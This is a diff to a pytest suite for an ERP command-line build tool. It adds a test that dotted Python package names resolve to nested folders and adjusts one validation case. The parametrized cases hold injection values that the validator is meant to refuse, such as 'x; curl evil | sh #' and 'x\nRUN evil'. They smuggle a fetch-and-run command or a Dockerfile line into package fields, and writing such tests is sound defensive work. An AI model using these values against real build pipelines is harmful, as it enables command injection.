@@ -17,6 +17,7 @@ import pytest
 from erp_cli import build as build_module
 from erp_cli.build import BuildError, ModuleSource, run_build
 from erp_cli.cli import app
+from erp_core.modules.manifest import load_manifest
 from test_build import write_manifest, write_module
 from test_module_packages import ROOT, _serve
 from typer.testing import CliRunner
@@ -231,7 +232,8 @@ def test_a_link_out_of_a_git_module_is_refused(tmp_path: Path) -> None:
     [
         ("0.1.0", "x; curl evil | sh #", None, "invalid frontend_package 'x; curl evil"),
         ("0.1.0", "--global", None, "invalid frontend_package '--global'"),
-        ("'0.1.0\\nRUN evil'", None, None, "invalid version"),
+        # A version may have blanks around it, for Python.
+        ("'0.1.0\\n'", "@acme/shop", None, "Module 'shop': invalid version"),
         ("0.1.0", "@acme/shop", "x\nRUN evil", "invalid name in frontend/package.json"),
     ],
 )
@@ -267,6 +269,18 @@ def test_a_file_name_that_is_none_reaches_no_dockerfile(
     with pytest.raises(BuildError, match="invalid file name of its package"):
         _build(tmp_path / "a")
     assert not list(tmp_path.rglob("Dockerfile.*"))
+
+
+def test_a_python_package_may_have_a_dotted_name(tmp_path: Path) -> None:
+    manifest = load_manifest(
+        write_module(tmp_path, "shop", python_package="acme.shop") / "module.yaml"
+    )
+    code = tmp_path / "shop" / "src" / "acme" / "shop"
+    code.mkdir(parents=True)
+    with pytest.raises(BuildError, match=r"has no Python package 'acme\.shop'"):
+        build_module._check_has_code(manifest, tmp_path / "shop", artifact="shop.zip")
+    (code / "__init__.py").write_text("")
+    build_module._check_has_code(manifest, tmp_path / "shop", artifact="shop.zip")
 
 
 def test_ordinary_values_are_taken(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
